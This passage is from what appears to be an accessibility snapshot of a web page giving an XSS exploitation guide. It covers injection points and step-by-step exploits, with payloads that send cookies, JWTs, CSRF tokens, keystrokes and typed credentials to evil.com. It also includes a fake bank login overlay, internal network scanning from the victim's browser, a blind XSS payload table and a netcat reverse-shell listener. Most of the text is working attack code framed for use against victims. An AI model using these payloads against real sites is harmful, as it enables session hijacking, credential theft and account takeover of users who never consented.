+          - generic [ref=e615]: "Content-Type: application/x-www-form-urlencoded"
+          - generic [ref=e616]: q=PAYLOAD&submit=Search
+        - paragraph [ref=e617]:
+          - strong [ref=e618]: "Test with Burp:"
+        - code [ref=e620]:
+          - generic [ref=e621]: 1. Intercept form submission
+          - generic [ref=e622]: 2. Replace field values with payload
+          - generic [ref=e623]: 3. Forward request
+          - generic [ref=e624]: 4. Check response
+        - heading "3. JSON Body (API endpoints)" [level=4] [ref=e625]
+        - paragraph [ref=e626]:
+          - strong [ref=e627]: "Location:"
+          - text: JSON values
+        - paragraph [ref=e628]:
+          - strong [ref=e629]: "Example:"
+        - code [ref=e631]:
+          - generic [ref=e632]: POST /api/user HTTP/1.1
+          - generic [ref=e633]: "Host: api.target.com"
+          - generic [ref=e634]: "Content-Type: application/json"
+          - generic [ref=e635]: "{"
+          - generic [ref=e636]: "\"name\": \"PAYLOAD\","
+          - generic [ref=e637]: "\"email\": \"test@test.com\","
+          - generic [ref=e638]: "\"bio\": \"PAYLOAD\""
+          - generic [ref=e639]: "}"
+        - paragraph [ref=e640]:
+          - strong [ref=e641]: "Test Payloads in JSON:"
+        - code [ref=e643]:
+          - generic [ref=e644]: "{\"name\": \"<script>alert(1)</script>\"}"
+          - generic [ref=e645]: "{\"name\": \"\\\"><svg/onload=alert(1)>\"}"
+          - generic [ref=e646]: "{\"name\": \"'; alert(1);//\"}"
+        - heading "4. HTTP Headers" [level=4] [ref=e647]
+        - paragraph [ref=e648]:
+          - strong [ref=e649]: "Location:"
+          - text: Any header value
+        - paragraph [ref=e650]:
+          - strong [ref=e651]: "Test each header:"
+        - code [ref=e653]:
+          - generic [ref=e654]: GET /page.php HTTP/1.1
+          - generic [ref=e655]: "Host: target.com"
+          - generic [ref=e656]: "User-Agent: <script>alert(1)</script>"
+          - generic [ref=e657]: "Referer: https://evil.com\"><script>alert(1)</script>"
+          - generic [ref=e658]: "X-Forwarded-For: <script>alert(1)</script>"
+          - generic [ref=e659]: "X-Real-IP: <script>alert(1)</script>"
+          - generic [ref=e660]: "Accept-Language: <script>alert(1)</script>"
+          - generic [ref=e661]: "Cookie: session=<script>alert(1)</script>"
+        - paragraph [ref=e662]:
+          - strong [ref=e663]: "How to test in Burp:"
+        - code [ref=e665]:
+          - generic [ref=e666]: 1. Intercept request
+          - generic [ref=e667]: 2. Add payload to each header
+          - generic [ref=e668]: 3. Check if header value is reflected in response
+          - generic [ref=e669]: 4. If reflected, test XSS payloads
+        - heading "5. File Upload - Filename" [level=4] [ref=e670]
+        - paragraph [ref=e671]:
+          - strong [ref=e672]: "Location:"
+          - text: Uploaded file name
+        - paragraph [ref=e673]:
+          - strong [ref=e674]: "Create malicious filename:"
+        - code [ref=e676]:
+          - generic [ref=e677]: "# Create file with XSS in name"
+          - generic [ref=e678]: touch '"><img src=x onerror=alert(1)>.jpg'
+          - generic [ref=e679]: touch '<script>alert(1)</script>.png'
+          - generic [ref=e680]: touch '"><svg/onload=alert(1)>.gif'
+          - generic [ref=e681]: "# Upload via browser or curl"
+          - generic [ref=e682]: curl -X POST -F "file=@\"><img src=x onerror=alert(1)>.jpg" http://target.com/upload.php
+        - paragraph [ref=e683]:
+          - strong [ref=e684]: "Check if filename is displayed:"
+        - list [ref=e685]:
+          - listitem [ref=e686]: After upload success message
+          - listitem [ref=e687]: In file listing page
+          - listitem [ref=e688]: In admin panel
+        - heading "6. File Upload - Content (Image Metadata)" [level=4] [ref=e689]
+        - paragraph [ref=e690]:
+          - strong [ref=e691]: "Inject into image EXIF:"
+        - code [ref=e693]:
+          - generic [ref=e694]: "# Install exiftool"
+          - generic [ref=e695]: sudo apt install exiftool
+          - generic [ref=e696]: "# Create base image"
+          - generic [ref=e697]: cp normal.jpg xss.jpg
+          - generic [ref=e698]: "# Inject payload into metadata"
+          - generic [ref=e699]: exiftool -Artist='"><img src=1 onerror=alert(document.domain)>' xss.jpg
+          - generic [ref=e700]: exiftool -Copyright='<script>alert(1)</script>' xss.jpg
+          - generic [ref=e701]: "# Upload the image"
+          - generic [ref=e702]: curl -X POST -F "image=@xss.jpg" http://target.com/upload.php
+          - generic [ref=e703]: "# Check if metadata is displayed"
+          - generic [ref=e704]: "# Often in gallery pages, user profiles, admin panels"
+        - heading "7. File Upload - SVG Content" [level=4] [ref=e705]
+        - paragraph [ref=e706]:
+          - strong [ref=e707]: "Create malicious SVG:"
+        - code [ref=e709]:
+          - generic [ref=e710]: <!-- save as xss.svg -->
+          - generic [ref=e711]: <svg xmlns="http://www.w3.org/2000/svg">
+          - generic [ref=e712]: <script>alert(1)</script>
+          - generic [ref=e713]: </svg>
+        - code [ref=e715]:
+          - generic [ref=e716]: <!-- Alternative SVG payload -->
+          - generic [ref=e717]: <svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+        - paragraph [ref=e718]:
+          - strong [ref=e719]: "Upload and reference:"
+        - code [ref=e721]:
+          - generic [ref=e722]: curl -X POST -F "file=@xss.svg" http://target.com/upload.php
+          - generic [ref=e723]: "# If SVG is displayed as image, script executes"
+          - generic [ref=e724]: "# If not, try referencing in img tag:"
+          - generic [ref=e725]: <img src="http://target.com/uploads/xss.svg">
+        - heading "8. Path Parameters" [level=4] [ref=e726]
+        - paragraph [ref=e727]:
+          - strong [ref=e728]: "Location:"
+          - text: URL path segments
+        - paragraph [ref=e729]:
+          - strong [ref=e730]: "Example:"
+        - code [ref=e732]:
+          - generic [ref=e733]: http://target.com/user/PAYLOAD/profile
+          - generic [ref=e734]: http://target.com/category/PAYLOAD/products
+        - paragraph [ref=e735]:
+          - strong [ref=e736]: "Test:"
+        - code [ref=e738]:
+          - generic [ref=e739]: "# Instead of numeric ID, try payload"
+          - generic [ref=e740]: http://target.com/user/<script>alert(1)</script>/profile
+          - generic [ref=e741]: http://target.com/user/"><svg/onload=alert(1)>/profile
+        - heading "9. Fragment/Hash" [level=4] [ref=e742]
+        - paragraph [ref=e743]:
+          - strong [ref=e744]: "Location:"
+          - text: "After # in URL"
+        - paragraph [ref=e745]:
+          - strong [ref=e746]: "Example:"
+        - code [ref=e748]:
+          - generic [ref=e749]: http://target.com/page.php#PAYLOAD
+          - generic [ref=e750]: http://target.com/profile#PAYLOAD
+        - paragraph [ref=e751]:
+          - strong [ref=e752]: "Test:"
+        - code [ref=e754]:
+          - generic [ref=e755]: http://target.com/page.php#<script>alert(1)</script>
+          - generic [ref=e756]: http://target.com/profile#javascript:alert(1)
+          - generic [ref=e757]: <!-- JavaScript often reads location.hash -->
+          - generic [ref=e758]: <script>
+          - generic [ref=e759]: var section = location.hash.substring(1);
+          - generic [ref=e760]: document.write(section); // Vulnerable!
+          - generic [ref=e761]: </script>
+        - heading "10. JavaScript Variables" [level=4] [ref=e762]
+        - paragraph [ref=e763]:
+          - strong [ref=e764]: "Location:"
+          - text: Inside existing script tags
+        - paragraph [ref=e765]:
+          - strong [ref=e766]: "Example vulnerable code:"
+        - code [ref=e768]:
+          - generic [ref=e769]: <script>
+          - generic [ref=e770]: var userId = <?php echo $_GET['id']; ?>;
+          - generic [ref=e771]: var userName = "<?php echo $_GET['name']; ?>";
+          - generic [ref=e772]: </script>
+        - paragraph [ref=e773]:
+          - strong [ref=e774]: "Test Payloads:"
+        - code [ref=e776]:
+          - generic [ref=e777]: <!-- For numeric variable (no quotes) -->
+          - generic [ref=e778]: "?id=1; alert(1); var x=1"
+          - generic [ref=e779]: <!-- For string variable (with quotes) -->
+          - generic [ref=e780]: "?name=\"; alert(1); var x=\""
+          - generic [ref=e781]: <!-- If quotes escaped -->
+          - generic [ref=e782]: "?name=\\'; alert(1);//"
+        - separator [ref=e783]
+        - heading "Complete Exploitation Examples" [level=2] [ref=e784]
+        - 'heading "Example 1: Reflected XSS in Search Parameter" [level=3] [ref=e785]'
+        - paragraph [ref=e786]:
+          - strong [ref=e787]: "Target:"
+          - code [ref=e788]: http://testphp.vulnweb.com/search.php?q=test
+        - paragraph [ref=e789]:
+          - strong [ref=e790]: "Step-by-step exploitation:"
+        - paragraph [ref=e791]:
+          - strong [ref=e792]: "Step 1: Initial test with locator"
+        - code [ref=e794]:
+          - generic [ref=e795]: "# Modify URL"
+          - generic [ref=e796]: "http://testphp.vulnweb.com/search.php?q='';!--\"<XSS>=&{()}"
+          - generic [ref=e797]: "# View source (Ctrl+U)"
+          - generic [ref=e798]: "# Search for \"<XSS>\""
+          - generic [ref=e799]: "# Found in: <div class=\"search-results\">'';!--\"<XSS>=&{()}</div>"
+          - generic [ref=e800]: "# Context: Between HTML tags"
+        - paragraph [ref=e801]:
+          - strong [ref=e802]: "Step 2: Test basic payload"
+        - code [ref=e804]:
+          - generic [ref=e805]: http://testphp.vulnweb.com/search.php?q=<script>alert(1)</script>
+        - paragraph [ref=e806]:
+          - strong [ref=e807]: "Step 3: Verify execution"
+        - code [ref=e809]:
+          - generic [ref=e810]: "# Alert box appears with \"1\""
+          - generic [ref=e811]: "# Confirmed XSS!"
+        - paragraph [ref=e812]:
+          - strong [ref=e813]: "Step 4: Create proof of concept"
+        - code [ref=e815]:
+          - generic [ref=e816]: <!-- poc.html -->
+          - generic [ref=e817]: <html>
+          - generic [ref=e818]: <body>
+          - generic [ref=e819]: <a href="http://testphp.vulnweb.com/search.php?q=<script>alert(document.cookie)</script>">
+          - generic [ref=e820]: Click for XSS Demo
+          - generic [ref=e821]: </a>
+          - generic [ref=e822]: </body>
+          - generic [ref=e823]: </html>
+        - paragraph [ref=e824]:
+          - strong [ref=e825]: "Step 5: Exploit to steal cookies"
+        - code [ref=e827]:
+          - generic [ref=e828]: <!-- Actual exploit URL -->
+          - generic [ref=e829]: http://testphp.vulnweb.com/search.php?q=<script>fetch('https://evil.com/steal?c='%2Bdocument.cookie)</script>
+          - generic [ref=e830]: "<!-- Note: %2B is URL encoded + -->"
+        - paragraph [ref=e831]:
+          - strong [ref=e832]: "What the exploit looks like when triggered:"
+        - code [ref=e834]:
+          - generic [ref=e835]: 1. Victim clicks link or visits URL
+          - generic [ref=e836]: "2. Browser executes: <script>fetch('https://evil.com/steal?c='+document.cookie)</script>"
+          - generic [ref=e837]: "3. Attacker's server receives: GET /steal?c=PHPSESSID=abc123"
+          - generic [ref=e838]: 4. Attacker can now hijack session
+        - 'heading "Example 2: XSS in Image Upload Filename" [level=3] [ref=e839]'
+        - paragraph [ref=e840]:
+          - strong [ref=e841]: "Target:"
+          - code [ref=e842]: http://target.com/user/profile
+          - text: (with image upload)
+        - paragraph [ref=e843]:
+          - strong [ref=e844]: "Step 1: Create malicious file"
+        - code [ref=e846]:
+          - generic [ref=e847]: touch '"><img src=x onerror=alert(document.domain)>.png'
+        - paragraph [ref=e848]:
+          - strong [ref=e849]: "Step 2: Upload via browser"
+        - code [ref=e851]:
+          - generic [ref=e852]: 1. Navigate to profile page
+          - generic [ref=e853]: 2. Click "Upload Avatar"
+          - generic [ref=e854]: 3. Select malicious file
+          - generic [ref=e855]: 4. Submit
+        - paragraph [ref=e856]:
+          - strong [ref=e857]: "Step 3: Check if filename is displayed"
+        - code [ref=e859]:
+          - generic [ref=e860]: "<!-- Vulnerable code on page: -->"
+          - generic [ref=e861]: <img src="/uploads/"><img src=x onerror=alert(document.domain)>.png">
+          - generic [ref=e862]: "<!-- This becomes: -->"
+          - generic [ref=e863]: <img src="/uploads/">
+          - generic [ref=e864]: <img src="x" onerror="alert(document.domain)">
+          - generic [ref=e865]: <!-- Script executes! -->
+        - paragraph [ref=e866]:
+          - strong [ref=e867]: "Step 4: Advanced exploitation"
+        - code [ref=e869]:
+          - generic [ref=e870]: "# Create more sophisticated payload"
+          - generic [ref=e871]: touch '"><script>fetch("https://evil.com/steal?c="+document.cookie)</script>.png'
+        - 'heading "Example 3: XSS in User-Agent Header" [level=3] [ref=e872]'
+        - paragraph [ref=e873]:
+          - strong [ref=e874]: "Target:"
+          - text: Admin panel log viewer
+        - paragraph [ref=e875]:
+          - strong [ref=e876]: "Step 1: Craft malicious request"
+        - code [ref=e878]:
+          - generic [ref=e879]: GET /admin/logs.php HTTP/1.1
+          - generic [ref=e880]: "Host: target.com"
+          - generic [ref=e881]: "User-Agent: <script>alert(1)</script>"
+          - generic [ref=e882]: "Cookie: admin_session=xyz"
+        - paragraph [ref=e883]:
+          - strong [ref=e884]: "Step 2: Send with curl"
+        - code [ref=e886]:
+          - generic [ref=e887]: curl -A "<script>alert(1)</script>" http://target.com/admin/logs.php
+        - paragraph [ref=e888]:
+          - strong [ref=e889]: "Step 3: Wait for admin to view logs"
+        - code [ref=e891]:
+          - generic [ref=e892]: 1. Admin views access logs
+          - generic [ref=e893]: 2. Your User-Agent executes in their browser
+          - generic [ref=e894]: 3. You can steal admin session
+        - paragraph [ref=e895]:
+          - strong [ref=e896]: "Step 4: Blind XSS payload"
+        - code [ref=e898]:
+          - generic [ref=e899]: curl -A '<script>fetch("https://evil.com/steal?c="+document.cookie)</script>' \
+          - generic [ref=e900]: http://target.com/admin/logs.php
+        - 'heading "Example 4: XSS in Contact Form (Blind)" [level=3] [ref=e901]'
+        - paragraph [ref=e902]:
+          - strong [ref=e903]: "Target:"
+          - text: Contact form that sends emails to admin
+        - paragraph [ref=e904]:
+          - strong [ref=e905]: "Step 1: Fill form fields"
+        - code [ref=e907]:
+          - generic [ref=e908]: "Name: <script src=\"https://evil.com/xss.js\"></script>"
+          - generic [ref=e909]: "Email: attacker@evil.com"
+          - generic [ref=e910]: "Message: Testing contact form"
+        - paragraph [ref=e911]:
+          - strong [ref=e912]: "Step 2: Setup blind XSS listener"
+        - code [ref=e914]:
+          - generic [ref=e915]: "# Create xss.js on your server"
+          - generic [ref=e916]: echo "fetch('https://evil.com/steal?c='+document.cookie)" > xss.js
+          - generic [ref=e917]: python3 -m http.server 8080
+        - paragraph [ref=e918]:
+          - strong [ref=e919]: "Step 3: Submit form"
+        - code [ref=e921]:
+          - generic [ref=e922]: curl -X POST http://target.com/contact.php \
+          - generic [ref=e923]: "-d \"name=<script src='http://evil.com:8080/xss.js'></script>\" \\"
+          - generic [ref=e924]: "-d \"email=test@test.com\" \\"
+          - generic [ref=e925]: "-d \"message=Hello\""
+        - paragraph [ref=e926]:
+          - strong [ref=e927]: "Step 4: Wait for admin to read message"
+        - code [ref=e929]:
+          - generic [ref=e930]: 1. Admin receives email notification
+          - generic [ref=e931]: 2. Opens admin panel to view message
+          - generic [ref=e932]: 3. Your script executes in admin browser
+          - generic [ref=e933]: 4. You receive admin cookies
+        - 'heading "Example 5: XSS in JSON API" [level=3] [ref=e934]'
+        - paragraph [ref=e935]:
+          - strong [ref=e936]: "Target:"
+          - text: API endpoint at
+          - code [ref=e937]: https://api.target.com/user/update
+        - paragraph [ref=e938]:
+          - strong [ref=e939]: "Step 1: Intercept API request"
+        - code [ref=e941]:
+          - generic [ref=e942]: POST /user/update HTTP/1.1
+          - generic [ref=e943]: "Host: api.target.com"
+          - generic [ref=e944]: "Content-Type: application/json"
+          - generic [ref=e945]: "Authorization: Bearer eyJhbGciOiJIUzI1NiIs..."
+          - generic [ref=e946]: "{\"name\":\"John\",\"bio\":\"Software engineer\"}"
+        - paragraph [ref=e947]:
+          - strong [ref=e948]: "Step 2: Inject XSS in JSON"
+        - code [ref=e950]:
+          - generic [ref=e951]: POST /user/update HTTP/1.1
+          - generic [ref=e952]: "Host: api.target.com"
+          - generic [ref=e953]: "Content-Type: application/json"
+          - generic [ref=e954]: "{\"name\":\"<img src=x onerror=alert(1)>\",\"bio\":\"test\"}"
+        - paragraph [ref=e955]:
+          - strong [ref=e956]: "Step 3: Check profile page"
+        - code [ref=e958]:
+          - generic [ref=e959]: "Navigate to: https://target.com/profile/123"
+          - generic [ref=e960]: If name is displayed without escaping, XSS triggers
+        - paragraph [ref=e961]:
+          - strong [ref=e962]: "Step 4: Steal JWT token"
+        - code [ref=e964]:
+          - generic [ref=e965]: "{\"name\":\"<script>fetch('https://evil.com/steal?token='+localStorage.getItem('jwt'))</script>\",\"bio\":\"test\"}"
+        - 'heading "Example 6: DOM-Based XSS" [level=3] [ref=e966]'
+        - paragraph [ref=e967]:
+          - strong [ref=e968]: "Target:"
+          - text: Page that uses
+          - code [ref=e969]: location.hash
+        - paragraph [ref=e970]:
+          - strong [ref=e971]: "Step 1: Identify vulnerable JavaScript"
+        - code [ref=e973]:
+          - generic [ref=e974]: "<!-- Page source shows: -->"
+          - generic [ref=e975]: <script>
+          - generic [ref=e976]: var section = location.hash.substring(1);
+          - generic [ref=e977]: document.getElementById("content").innerHTML = section;
+          - generic [ref=e978]: </script>
+        - paragraph [ref=e979]:
+          - strong [ref=e980]: "Step 2: Test with payload"
+        - code [ref=e982]:
+          - generic [ref=e983]: http://target.com/page.html#<img src=x onerror=alert(1)>
+        - paragraph [ref=e984]:
+          - strong [ref=e985]: "Step 3: Exploit"
+        - code [ref=e987]:
+          - generic [ref=e988]: http://target.com/page.html#<script>fetch('https://evil.com/steal?c='+document.cookie)</script>
+        - paragraph [ref=e989]:
+          - strong [ref=e990]: "Step 4: Create redirect"
+        - code [ref=e992]:
+          - generic [ref=e993]: <!-- Attacker's page that redirects to exploit -->
+          - generic [ref=e994]: <script>
+          - generic [ref=e995]: window.location = "http://target.com/page.html#<script>fetch('https://evil.com/steal?c='+document.cookie)</script>";
+          - generic [ref=e996]: </script>
+        - separator [ref=e997]
+        - heading "Real Attack Scenarios" [level=2] [ref=e998]
+        - 'heading "Scenario 1: Session Hijacking" [level=3] [ref=e999]'
+        - paragraph [ref=e1000]:
+          - strong [ref=e1001]: "What happens when victim clicks malicious link:"
+        - paragraph [ref=e1002]:
+          - strong [ref=e1003]: "Attacker sends:"
+        - code [ref=e1005]:
+          - generic [ref=e1006]: <a href="http://bank.com/search.php?q=<script>fetch('https://evil.com/steal?c='%2Bdocument.cookie)</script>">
+          - generic [ref=e1007]: Check out this amazing deal!
+          - generic [ref=e1008]: </a>
+        - paragraph [ref=e1009]:
+          - strong [ref=e1010]: "Victim clicks link:"
+        - code [ref=e1012]:
+          - generic [ref=e1013]: 1. Victim is logged into bank.com
+          - generic [ref=e1014]: "2. Browser navigates to:"
+          - generic [ref=e1015]: http://bank.com/search.php?q=<script>fetch('https://evil.com/steal?c='+document.cookie)</script>
+          - generic [ref=e1016]: 3. Script executes
+          - generic [ref=e1017]: 4. Sends cookie to evil.com
+        - paragraph [ref=e1018]:
+          - strong [ref=e1019]: "Attacker receives:"
+        - code [ref=e1021]:
+          - generic [ref=e1022]: GET /steal?c=sessionid=ABCD1234; user=johndoe
+        - paragraph [ref=e1023]:
+          - strong [ref=e1024]: "Attacker hijacks session:"
+        - code [ref=e1026]:
+          - generic [ref=e1027]: 1. Open browser
+          - generic [ref=e1028]: 2. Set cookie to sessionid=ABCD1234
+          - generic [ref=e1029]: 3. Access bank.com as victim
+          - generic [ref=e1030]: 4. Transfer money, view account, change password
+        - 'heading "Scenario 2: Credential Theft via Fake Login" [level=3] [ref=e1031]'
+        - paragraph [ref=e1032]:
+          - strong [ref=e1033]: "Attacker crafts XSS that injects fake login form:"
+        - code [ref=e1035]:
+          - generic [ref=e1036]: <script>
+          - generic [ref=e1037]: // Create fake login overlay
+          - generic [ref=e1038]: var div = document.createElement('div');
+          - generic [ref=e1039]: "div.innerHTML = `"
+          - generic [ref=e1040]: <div style="position:fixed;top:0;left:0;width:100%;height:100%;background:black;z-index:9999">
+          - generic [ref=e1041]: <div style="background:white;width:400px;margin:200px auto;padding:20px">
+          - generic [ref=e1042]: <h2>Session expired. Please login again.</h2>
+          - generic [ref=e1043]: <input type="text" id="user" placeholder="Username">
+          - generic [ref=e1044]: <input type="password" id="pass" placeholder="Password">
+          - generic [ref=e1045]: <button onclick="steal()">Login</button>
+          - generic [ref=e1046]: </div>
+          - generic [ref=e1047]: </div>
+          - generic [ref=e1048]: "`;"
+          - generic [ref=e1049]: document.body.appendChild(div);
+          - generic [ref=e1050]: "function steal() {"
+          - generic [ref=e1051]: var user = document.getElementById('user').value;
+          - generic [ref=e1052]: var pass = document.getElementById('pass').value;
+          - generic [ref=e1053]: fetch('https://evil.com/steal?u='+user+'&p='+pass);
+          - generic [ref=e1054]: alert('Login successful! Redirecting...');
+          - generic [ref=e1055]: location.reload();
+          - generic [ref=e1056]: "}"
+          - generic [ref=e1057]: </script>
+        - paragraph [ref=e1058]:
+          - strong [ref=e1059]: "What victim sees:"
+        - code [ref=e1061]:
+          - generic [ref=e1062]: 1. Normal bank website
+          - generic [ref=e1063]: "2. Suddenly popup appears: \"Session expired\""
+          - generic [ref=e1064]: 3. Victim enters username/password
+          - generic [ref=e1065]: 4. Credentials sent to attacker
+          - generic [ref=e1066]: 5. Page reloads (looks normal)
+          - generic [ref=e1067]: 6. Victim thinks it was a glitch
+        - 'heading "Scenario 3: CSRF Token Theft & Action Execution" [level=3] [ref=e1068]'
+        - paragraph [ref=e1069]:
+          - strong [ref=e1070]: "Attacker steals CSRF token and performs action:"
+        - code [ref=e1072]:
+          - generic [ref=e1073]: <script>
+          - generic [ref=e1074]: "// Step 1: Get page with CSRF token"
+          - generic [ref=e1075]: fetch('/settings')
+          - generic [ref=e1076]: .then(response => response.text())
+          - generic [ref=e1077]: ".then(html => {"
+          - generic [ref=e1078]: "// Step 2: Extract CSRF token"
+          - generic [ref=e1079]: var match = html.match(/name="csrf" value="([^"]+)"/);
+          - generic [ref=e1080]: var token = match[1];
+          - generic [ref=e1082]: "// Step 3: Change email using token"
+          - generic [ref=e1083]: "fetch('/change-email', {"
+          - generic [ref=e1084]: "method: 'POST',"
+          - generic [ref=e1085]: "headers: {'Content-Type': 'application/x-www-form-urlencoded'},"
+          - generic [ref=e1086]: "body: 'csrf=' + token + '&email=hacker@evil.com'"
+          - generic [ref=e1087]: "});"
+          - generic [ref=e1089]: "// Step 4: Send token to attacker"
+          - generic [ref=e1090]: fetch('https://evil.com/steal?token=' + token);
+          - generic [ref=e1091]: "});"
+          - generic [ref=e1092]: </script>
+        - paragraph [ref=e1093]:
+          - strong [ref=e1094]: "Result:"
+        - code [ref=e1096]:
+          - generic [ref=e1097]: 1. Victim's email changed to hacker@evil.com
+          - generic [ref=e1098]: 2. Attacker can request password reset
+          - generic [ref=e1099]: 3. Account takeover complete
+        - 'heading "Scenario 4: Internal Network Scanning" [level=3] [ref=e1100]'
+        - paragraph [ref=e1101]:
+          - strong [ref=e1102]: "Attacker scans internal network from victim’s browser:"
+        - code [ref=e1104]:
+          - generic [ref=e1105]: <script>
+          - generic [ref=e1106]: // Scan for internal services
+          - generic [ref=e1107]: var internalIPs = [
+          - generic [ref=e1108]: "'192.168.1.1', // Router"
+          - generic [ref=e1109]: "'10.0.0.1', // Gateway"
+          - generic [ref=e1110]: "'172.16.0.1', // Internal server"
+          - generic [ref=e1111]: "'127.0.0.1:8080', // Local dev server"
+          - generic [ref=e1112]: "'192.168.1.100' // Internal web server"
+          - generic [ref=e1113]: "];"
+          - generic [ref=e1114]: "internalIPs.forEach(function(ip) {"
+          - generic [ref=e1115]: var img = new Image();
+          - generic [ref=e1116]: img.src = 'http://' + ip + '/favicon.ico';
+          - generic [ref=e1117]: "img.onload = function() {"
+          - generic [ref=e1118]: // Service is up
+          - generic [ref=e1119]: fetch('https://evil.com/scan?ip=' + ip + '&status=up');
+          - generic [ref=e1120]: "};"
+          - generic [ref=e1121]: "img.onerror = function() {"
+          - generic [ref=e1122]: // Service is down
+          - generic [ref=e1123]: fetch('https://evil.com/scan?ip=' + ip + '&status=down');
+          - generic [ref=e1124]: "};"
+          - generic [ref=e1125]: "});"
+          - generic [ref=e1126]: </script>
+        - paragraph [ref=e1127]:
+          - strong [ref=e1128]: "Attacker discovers:"
+        - code [ref=e1130]:
+          - generic [ref=e1131]: "- Internal Jenkins server at 192.168.1.100:8080"
+          - generic [ref=e1132]: "- Internal GitLab at 10.0.0.50"
+          - generic [ref=e1133]: "- Router admin interface at 192.168.1.1"
+        - 'heading "Scenario 5: Persistent XSS in Comment System" [level=3] [ref=e1134]'
+        - paragraph [ref=e1135]:
+          - strong [ref=e1136]: "Step 1: Attacker posts comment:"
+        - code [ref=e1138]:
+          - generic [ref=e1139]: "Great article! Check my website:"
+          - generic [ref=e1140]: <script src="https://evil.com/persistent.js"></script>
+        - paragraph [ref=e1141]:
+          - strong [ref=e1142]: "Step 2: Every visitor sees comment:"
+        - code [ref=e1144]:
+          - generic [ref=e1145]: 1. User visits article page
+          - generic [ref=e1146]: 2. Comment loads with script
+          - generic [ref=e1147]: 3. Script executes in their browser
+          - generic [ref=e1148]: 4. Attacker gets their cookies/session
+        - paragraph [ref=e1149]:
+          - strong [ref=e1150]: "Step 3: Persistent payload:"
+        - code [ref=e1152]:
+          - generic [ref=e1153]: // persistent.js - Loads on every page view
+          - generic [ref=e1154]: "setInterval(function() {"
+          - generic [ref=e1155]: // Steal cookies every 10 seconds
+          - generic [ref=e1156]: fetch('https://evil.com/steal?c=' + document.cookie);
+          - generic [ref=e1158]: // Steal keystrokes
+          - generic [ref=e1159]: "document.addEventListener('keypress', function(e) {"
+          - generic [ref=e1160]: fetch('https://evil.com/keylog?k=' + e.key);
+          - generic [ref=e1161]: "});"
+          - generic [ref=e1162]: "}, 10000);"
+        - separator [ref=e1163]
+        - heading "Blind XSS Methodology" [level=2] [ref=e1164]
+        - heading "What is Blind XSS?" [level=3] [ref=e1165]
+        - paragraph [ref=e1166]: Blind XSS occurs when the payload is stored and executed later in a different context (admin panel, log viewer, support dashboard).
+        - heading "Setup for Blind XSS" [level=3] [ref=e1167]
+        - paragraph [ref=e1168]:
+          - strong [ref=e1169]: "Step 1: Create callback server"
+        - code [ref=e1171]:
+          - generic [ref=e1172]: "# Using XSS Hunter (recommended)"
+          - generic [ref=e1173]: https://xsshunter.com/
+          - generic [ref=e1174]: "# Or setup your own"
+          - generic [ref=e1175]: python3 -m http.server 8080
+          - generic [ref=e1176]: "nc -lvnp 443 # For reverse shells"
+        - paragraph [ref=e1177]:
+          - strong [ref=e1178]: "Step 2: Create payloads"
+        - code [ref=e1180]:
+          - generic [ref=e1181]: <!-- Basic callback -->
+          - generic [ref=e1182]: <script>fetch('https://evil.com/steal?c='+document.cookie)</script>
+          - generic [ref=e1183]: <!-- XSS Hunter style -->
+          - generic [ref=e1184]: <script src="https://your-instance.xsshunter.com/payload.js"></script>
+          - generic [ref=e1185]: <!-- Image callback -->
+          - generic [ref=e1186]: <img src="x" onerror="this.src='https://evil.com/log?c='+document.cookie">
+          - generic [ref=e1187]: <!-- Multi-vector payload -->
+          - generic [ref=e1188]: <script>
+          - generic [ref=e1189]: // Send document data
+          - generic [ref=e1190]: "fetch('https://evil.com/steal', {"
+          - generic [ref=e1191]: "method: 'POST',"
+          - generic [ref=e1192]: "body: JSON.stringify({"
+          - generic [ref=e1193]: "url: location.href,"
+          - generic [ref=e1194]: "cookie: document.cookie,"
+          - generic [ref=e1195]: "localStorage: localStorage,"
+          - generic [ref=e1196]: "session: sessionStorage,"
+          - generic [ref=e1197]: "userAgent: navigator.userAgent"
+          - generic [ref=e1198]: "})"
+          - generic [ref=e1199]: "});"
+          - generic [ref=e1200]: </script>
+        - paragraph [ref=e1201]:
+          - strong [ref=e1202]: "Step 3: Inject everywhere"
+        - table [ref=e1203]:
+          - rowgroup [ref=e1204]:
+            - row "Location Payload" [ref=e1205]:
+              - columnheader "Location" [ref=e1206]
+              - columnheader "Payload" [ref=e1207]
+          - rowgroup [ref=e1208]:
+            - row "Contact form name <script src=\"https://evil.com/xss.js\"></script>" [ref=e1209]:
+              - cell "Contact form name" [ref=e1210]
+              - cell "<script src=\"https://evil.com/xss.js\"></script>" [ref=e1211]:
+                - code [ref=e1212]: <script src="https://evil.com/xss.js"></script>
+            - row "Contact form email \"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1213]:
+              - cell "Contact form email" [ref=e1214]
+              - cell "\"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1215]:
+                - code [ref=e1216]: "\"><script src=\"https://evil.com/xss.js\"></script>"
+            - row "Contact form message <img src=x onerror=\"fetch('https://evil.com/steal')\">" [ref=e1217]:
+              - cell "Contact form message" [ref=e1218]
+              - cell "<img src=x onerror=\"fetch('https://evil.com/steal')\">" [ref=e1219]:
+                - code [ref=e1220]: <img src=x onerror="fetch('https://evil.com/steal')">
+            - row "Feedback form javascript:fetch('https://evil.com/steal')" [ref=e1221]:
+              - cell "Feedback form" [ref=e1222]
+              - cell "javascript:fetch('https://evil.com/steal')" [ref=e1223]:
+                - code [ref=e1224]: javascript:fetch('https://evil.com/steal')
+            - row "Support ticket </textarea><script src=\"https://evil.com/xss.js\"></script>" [ref=e1225]:
+              - cell "Support ticket" [ref=e1226]
+              - cell "</textarea><script src=\"https://evil.com/xss.js\"></script>" [ref=e1227]:
+                - code [ref=e1228]: </textarea><script src="https://evil.com/xss.js"></script>
+            - 'row "User-Agent header User-Agent: <script src=\"https://evil.com/xss.js\"></script>" [ref=e1229]':
+              - cell "User-Agent header" [ref=e1230]
+              - 'cell "User-Agent: <script src=\"https://evil.com/xss.js\"></script>" [ref=e1231]':
+                - code [ref=e1232]: "User-Agent: <script src=\"https://evil.com/xss.js\"></script>"
+            - 'row "Referer header Referer: https://evil.com\"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1233]':
+              - cell "Referer header" [ref=e1234]
+              - 'cell "Referer: https://evil.com\"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1235]':
+                - code [ref=e1236]: "Referer: https://evil.com\"><script src=\"https://evil.com/xss.js\"></script>"
+            - row "IP address field 127.0.0.1\"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1237]:
+              - cell "IP address field" [ref=e1238]
+              - cell "127.0.0.1\"><script src=\"https://evil.com/xss.js\"></script>" [ref=e1239]:
